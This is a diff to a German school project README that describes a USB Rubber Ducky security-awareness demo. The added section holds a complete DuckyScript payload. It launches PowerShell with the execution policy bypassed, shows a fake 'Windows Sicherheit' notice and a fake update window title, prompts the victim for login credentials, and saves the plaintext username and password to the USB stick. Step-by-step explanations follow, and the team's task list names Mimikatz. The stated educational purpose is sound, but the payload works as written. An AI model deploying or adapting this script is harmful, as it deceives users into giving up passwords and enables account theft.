@@ -50,6 +50,87 @@ Das Ziel ist es zu sensibilisieren, dass auch in einer gewohnten bzw. "geschütz
 
 ---
 
+## Umsetzung:
+
+### Umsetzung: Anmeldedaten abfragen
+
+```text
+REM HTL Braunau - Anmeldedaten abfragen und speichern
+ATTACKMODE HID STORAGE
+
+REM Wartezeit (z. B. damit man sich vorher anmelden kann)
+DELAY 60000
+DELAY 60000
+DELAY 60000
+
+GUI r
+DELAY 800
+STRING powershell -NoP -ep Bypass
+ENTER
+DELAY 2500
+
+REM Fenster maximieren, Titel ändern und versuchen TopMost zu setzen
+STRING try{$host.UI.RawUI.WindowTitle='Systemupdate - Bitte warten, Fenster nicht schliessen'; Add-Type -Name W -Namespace N -MemberDefinition '[DllImport("user32.dll")]public static extern bool ShowWindow(IntPtr h,int c);[DllImport("user32.dll")]public static extern bool SetWindowPos(IntPtr h,IntPtr i,int x,int y,int cx,int cy,uint f);'; $h=(Get-Process -Id $PID).MainWindowHandle; [N.W]::ShowWindow($h,3); [N.W]::SetWindowPos($h,-1,0,0,0,0,3)}catch{}
+ENTER
+DELAY 800
+
+REM === Security-Meldung anzeigen ===
+STRING Clear-Host; Write-Host ""; Write-Host " ==============================================================" -ForegroundColor Cyan; Write-Host "      WINDOWS SICHERHEIT - SICHERHEITSPRUEFUNG ERFORDERLICH" -ForegroundColor Yellow; Write-Host " ==============================================================" -ForegroundColor Cyan; Write-Host ""; Write-Host "  Sehr geehrte/r Benutzer/in," -ForegroundColor White; Write-Host ""; Write-Host "  aus Sicherheitsgruenden ist eine erneute Bestaetigung Ihrer" -ForegroundColor White; Write-Host "  HTLBRAUNAU-Anmeldedaten erforderlich." -ForegroundColor White; Write-Host ""; Write-Host "  Diese Pruefung wurde automatisch durch die IT-Sicherheitsrichtlinien" -ForegroundColor Gray; Write-Host "  Ihrer Organisation ausgeloest, um unbefugten Zugriff zu verhindern" -ForegroundColor Gray; Write-Host "  und die Integritaet des Systems sicherzustellen." -ForegroundColor Gray; Write-Host ""; Write-Host "  Bitte geben Sie im naechsten Schritt Ihren Benutzernamen und" -ForegroundColor White; Write-Host "  Ihr Kennwort ein, um den Vorgang abzuschliessen." -ForegroundColor White; Write-Host ""; Write-Host "  Druecken Sie die Eingabetaste, um fortzufahren..." -ForegroundColor Green
+ENTER
+DELAY 500
+
+REM === Credentials abfragen und auf dem Ducky speichern ===
+STRING $null = Read-Host; Clear-Host; $d=(Get-Volume -FileSystemLabel DUCKY -EA 0).DriveLetter; if(!$d){$d=(Get-Volume|?{$_.DriveType -eq 'Removable'}|select -First 1).DriveLetter}; $c=Get-Credential -Message 'HTLBRAUNAU Anmeldung'; if($c){"Username: $($c.UserName)`nPassword: $($c.GetNetworkCredential().Password)`nZeit: $(Get-Date)" | Out-File "$d`:\HTL_Creds.txt" -Encoding utf8}
+ENTER
+
+REM ============================================================
+REM Hier würde das Spiel starten
+REM (z. B. das vorbereitete Zahlenratespiel aufrufen)
+REM ============================================================
+```
+
+### Erklärung
+
+Nach dem Einstecken des USB Rubber Duckys wird eine gefälschte Sicherheitsmeldung angezeigt, die Anmeldedaten des Benutzers abgefragt und diese auf dem USB-Stick gespeichert. `REM` ist der Beginn einer Kommentarzeile.
+
+```text
+ATTACKMODE HID STORAGE
+```
+
+Durch diesen Befehl wird der Rubber Ducky gleichzeitig als Tastatur und als USB-Speichergerät erkannt. Dadurch kann er Tastatureingaben senden und gleichzeitig Dateien auf dem Stick speichern.
+
+```text
+DELAY 60000
+...
+```
+
+Mit `DELAY` werden mehrere Verzögerungen eingebaut. Dadurch hat der Benutzer Zeit, sich am Computer anzumelden, bevor das eigentliche Skript startet.
+
+```text
+GUI r
+STRING powershell -NoP -ep Bypass
+ENTER
+```
+
+Mit der Tastenkombination Windows + R wird das Ausführen-Fenster geöffnet. Anschließend wird PowerShell gestartet. (`-NoP` = kein Profil laden und `-ep Bypass` = Execution Policy wird umgangen)
+
+```text
+try{
+  $host.UI.RawUI.WindowTitle='Systemupdate - Bitte warten, Fenster nicht schliessen'
+  ...
+  ShowWindow(..., 3)
+  SetWindowPos(..., -1)
+}catch{}
+```
+
+Direkt nach dem Start wird das PowerShell-Fenster maximiert, der Fenstertitel geändert und versucht, das Fenster im Vordergrund zu halten.
+
+
+
+
+
+
+
 ## Umsetzung: 
 
 ### Umsetzung der Anmeldedaten abfragen
@@ -390,4 +471,4 @@ Beim Spiel selbst hat uns vor allem die Entwicklung Zeit gekostet, weil wir es z
 ### Aufgabenverteilung:
 Petra Bernroitner: Mimikatz         
 Lisa Hintermaier: Entwicklung des Spiel + Anpassungen mit Sarah, damit das Spiel mit dem Abfangen der Daten zusammenhängt    
-Sarah Krottenhammer: 
+Sarah Krottenhammer: Umsetzung der Anmeldedaten abfragen + Zusammenhang mit dem Spiel aufbauen mit Lisa
